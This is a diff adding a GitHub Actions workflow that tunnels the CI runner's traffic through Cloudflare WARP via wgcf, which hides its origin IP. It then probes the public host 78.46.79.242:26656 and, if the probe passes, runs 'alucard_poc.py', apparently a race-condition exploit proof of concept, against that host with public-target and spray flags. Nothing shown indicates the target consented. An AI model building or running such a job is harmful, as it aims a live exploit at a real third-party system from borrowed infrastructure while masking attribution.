@@ -1,0 +1,48 @@
+name: warp-egress
+on:
+  workflow_dispatch:
+  push:
+    paths:
+      - '.github/workflows/warp.yml'
+
+jobs:
+  warp:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 12
+    steps:
+      - uses: actions/checkout@v4
+      - name: setup warp
+        run: |
+          sudo apt-get update -qq
+          sudo apt-get install -y -qq wireguard-tools curl jq
+          URL=$(curl -s https://api.github.com/repos/ViRb3/wgcf/releases/latest | jq -r '.assets[] | select(.name|test("linux_amd64")) | .browser_download_url' | head -1)
+          echo "WGCF=$URL"
+          curl -sL "$URL" -o /tmp/wgcf && chmod +x /tmp/wgcf
+          cd /tmp && /tmp/wgcf register --accept-tos && /tmp/wgcf generate
+          ls -la /tmp/wgcf-profile.conf && sed -e 's/^PrivateKey = .*/PrivateKey = <redacted>/' /tmp/wgcf-profile.conf | head -20 || true
+          ADDR=$(grep -E '^Address' /tmp/wgcf-profile.conf | head -1 | sed 's/.*= *//; s/,.*//')
+          echo "ADDR=$ADDR"
+          sudo ip link add dev wgcf type wireguard
+          sudo wg setconf wgcf /tmp/wgcf-profile.conf
+          sudo ip addr add "$ADDR" dev wgcf
+          sudo ip link set up dev wgcf
+          sudo ip route replace default dev wgcf
+          echo "egress_after_warp=$(curl -4 -s -m 15 https://ifconfig.me || true)"
+          ip -4 addr show wgcf | head -5
+      - name: accept
+        run: |
+          sudo python3 scripts/accept.py | tee accept.log
+          python3 scripts/mptcp_connect_probe.py 78.46.79.242:26656 | tee mptcp.log || true
+      - name: race-if-pass
+        run: |
+          if grep -q "PASS-OPTIONS" accept.log; then
+            sudo PYTHONUNBUFFERED=1 timeout 340 python3 alucard_poc.py 78.46.79.242:26656 --allow-public --duration 180 --workers 2 --spray 1 --spray-rate 1 2>&1 | tee race.log
+          else
+            echo "accept not PASS; skipping race" | tee race.log
+          fi
+      - name: summary
+        if: always()
+        run: |
+          echo "=== accept.log ==="; cat accept.log 2>/dev/null || true
+          echo "=== mptcp.log ==="; cat mptcp.log 2>/dev/null || true
+          echo "=== race.log tail ==="; tail -30 race.log 2>/dev/null || true
